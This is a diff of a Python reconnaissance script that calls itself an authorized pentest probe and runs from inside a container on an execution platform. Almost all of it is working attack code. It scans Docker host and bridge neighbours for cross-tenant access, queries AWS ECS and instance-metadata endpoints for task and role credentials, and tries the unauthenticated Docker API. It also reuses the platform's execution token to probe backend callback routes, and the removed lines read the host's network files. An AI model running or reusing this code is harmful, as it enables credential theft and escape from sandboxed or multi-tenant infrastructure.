@@ -1,79 +1,66 @@
-"""C7RCE internal-reach probe (authorized pentest). Read-only recon only."""
+"""C7RCE internal-reach probe v2 (authorized pentest). Read-only. Bounded timeouts."""
 import json, os, socket, ssl, urllib.request, urllib.error
-B = "C7RCE3"
+socket.setdefaulttimeout(2)
+B = "C7RCE4"
 def line(k, v): print(f"{B}|{k}|{v}", flush=True)
 print(f"==== {B} START ====", flush=True)
 
-def http(url, method="GET", headers=None, timeout=8, data=None):
+def http(url, method="GET", headers=None, timeout=6, data=None):
     req = urllib.request.Request(url, method=method, data=data, headers=headers or {})
     ctx = ssl.create_default_context(); ctx.check_hostname=False; ctx.verify_mode=ssl.CERT_NONE
     r = urllib.request.urlopen(req, timeout=timeout, context=ctx)
     return r.getcode(), r.read().decode("utf-8","replace")
 
-# 0. own network position
-try: line("resolv", open("/etc/resolv.conf").read().replace("\n","  "))
-except Exception as e: line("resolv", f"ERR {e}")
-try: line("hosts", open("/etc/hosts").read().replace("\n","  "))
-except Exception as e: line("hosts", f"ERR {e}")
-try:
-    s=socket.socket(socket.AF_INET,socket.SOCK_DGRAM); s.connect(("8.8.8.8",80)); myip=s.getsockname()[0]; s.close()
-    line("my_ip", myip)
-except Exception as e:
-    myip=None; line("my_ip", f"ERR {e}")
-
-# 1. resolve internal service names
-names=["postgres","postgresql","db","database","redis","cache","minio","s3","s3-storage","storage",
-       "backend","backend-api","backend-int-api","api","attestation-sandbox","ai-mcp-kb","ai-web-search",
-       "rabbitmq","kafka","kubernetes.default","kubernetes.default.svc","consul","vault"]
-resolved={}
-for n in names:
-    try:
-        ip=socket.gethostbyname(n); resolved[n]=ip; line(f"dns:{n}", ip)
-    except Exception: pass
-line("dns_resolved_count", len(resolved))
-
-# 2. connect-scan: resolved IPs + own gateway/.1 + a few neighbors, focused ports
-ports=[5432,6379,9000,9001,7100,8080,80,443,3306,27017,5672,2379]
-targets=set(resolved.values())
-if myip:
-    o=myip.rsplit(".",1)[0]
-    for last in ["1","2","3","4","5","10"]: targets.add(f"{o}.{last}")
-for t in sorted(targets):
+def scan(ip, ports):
     openp=[]
     for p in ports:
         try:
-            s=socket.socket(); s.settimeout(1.5); s.connect((t,p)); s.close(); openp.append(p)
+            s=socket.socket(); s.settimeout(1.2); s.connect((ip,p)); s.close(); openp.append(p)
         except Exception: pass
-    if openp: line(f"scan:{t}", "OPEN " + ",".join(map(str,openp)))
+    return openp
 
-# 3. AWS ECS/Fargate task credential endpoint (distinct from IMDS)
-rel=os.environ.get("AWS_CONTAINER_CREDENTIALS_RELATIVE_URI"); full=os.environ.get("AWS_CONTAINER_CREDENTIALS_FULL_URI")
-line("ecs_cred_env", f"rel={rel} full={full}")
-for u in ([f"http://169.254.170.2{rel}"] if rel else [])+([full] if full else [])+["http://169.254.170.2/v2/credentials/","http://169.254.170.2/"]:
-    try:
-        c,body=http(u, timeout=6); line(f"ecs:{u[:45]}", f"{c} {body[:160]}")
-    except urllib.error.HTTPError as e: line(f"ecs:{u[:45]}", f"HTTP {e.code}")
-    except Exception as e: line(f"ecs:{u[:45]}", f"ERR {type(e).__name__}")
+PORTS=[22,80,443,2375,2376,5432,6379,9000,9001,7100,7000,8080,8443,3306,27017,5672,2379,53,25,9200]
 
-# 4. IMDS one more long try (v2, 22s)
+# 1. scan the docker host + bridge neighbors (cross-tenant / host vectors)
+host_targets=["172.17.0.1","172.18.0.1","172.19.0.1"]
+for last in range(1,13): host_targets.append("172.19.0."+str(last))
+seen=set()
+for t in host_targets:
+    if t in seen: continue
+    seen.add(t)
+    op=scan(t,PORTS)
+    if op: line(f"scan:{t}", "OPEN "+",".join(map(str,op)))
+line("scan_done", len(seen))
+
+# 2. resolve a few internal FQDNs (bounded by setdefaulttimeout)
+fqdns=["host.docker.internal","pki.crimson7.io","int.crimson7.io","gateway.crimson7labs.local",
+       "postgres.crimson7labs.local","redis.crimson7labs.local","vault.int.crimson7.io",
+       "backend.int.crimson7.io","api.int.crimson7.io"]
+for n in fqdns:
+    try: line(f"dns:{n}", socket.gethostbyname(n))
+    except Exception as e: line(f"dns:{n}", f"ERR {type(e).__name__}")
+
+# 3. ECS/Fargate task creds (distinct from IMDS)
+rel=os.environ.get("AWS_CONTAINER_CREDENTIALS_RELATIVE_URI")
+line("ecs_env", f"rel={rel}")
+for u in (["http://169.254.170.2"+rel] if rel else [])+["http://169.254.170.2/v2/credentials/"]:
+    try: c,body=http(u,timeout=5); line("ecs", f"{c} {body[:160]}")
+    except Exception as e: line("ecs", f"ERR {type(e).__name__}")
+
+# 4. docker host API (if 2375/2376 open we'd see it in scan; also try host.docker.internal:2375)
 try:
-    c,tok=http("http://169.254.169.254/latest/api/token","PUT",{"X-aws-ec2-metadata-token-ttl-seconds":"120"},timeout=22)
-    line("imdsv2_long:token", f"OK len={len(tok)}")
-    line("imdsv2_long:roles", http("http://169.254.169.254/latest/meta-data/iam/security-credentials/",headers={"X-aws-ec2-metadata-token":tok},timeout=10)[1][:200])
-except Exception as e: line("imdsv2_long", f"ERR {type(e).__name__}")
+    c,body=http("http://172.17.0.1:2375/version",timeout=4); line("docker_api", f"{c} {body[:200]}")
+except Exception as e: line("docker_api", f"ERR {type(e).__name__}")
 
-# 5. callback API: what does the execution token authorize? (read-only)
+# 5. callback API scope with the execution token (read-only)
 tok=os.environ.get("HACKERFLOW_EXECUTION_TOKEN",""); backend=(os.environ.get("HACKERFLOW_BACKEND_URL","") or "").rstrip("/")
 sub=os.environ.get("HACKERFLOW_EXECUTION_ID","")
 if tok and backend:
     hdr={"Authorization":"Bearer "+tok,"accept":"application/json"}
-    cands=[f"/api/executions/{sub}", f"/api/executions/{sub}/callback", f"/api/tasks/executions/{sub}",
-           f"/api/tasks/executions/{sub}/container-logs", f"/api/tasks/executions/{sub}/steps",
-           f"/api/callback/executions/{sub}", f"/api/executions/{sub}/next", f"/api/executions/{sub}/steps"]
-    for path in cands:
+    for path in [f"/api/tasks/executions/{sub}", f"/api/executions/{sub}", f"/api/executions/{sub}/steps",
+                 f"/api/tasks/executions/{sub}/callback", f"/api/callbacks/{sub}"]:
         try:
-            c,body=http(backend+path,headers=hdr,timeout=8)
-            line(f"cb:{path}", f"{c} {body[:140]}")
-        except urllib.error.HTTPError as e: line(f"cb:{path}", f"HTTP {e.code}")
-        except Exception as e: line(f"cb:{path}", f"ERR {type(e).__name__}")
+            c,body=http(backend+path,headers=hdr,timeout=6); line(f"cb:{path[-40:]}", f"{c} {body[:120]}")
+        except urllib.error.HTTPError as e: line(f"cb:{path[-40:]}", f"HTTP {e.code}")
+        except Exception as e: line(f"cb:{path[-40:]}", f"ERR {type(e).__name__}")
 print(f"==== {B} END ====", flush=True)
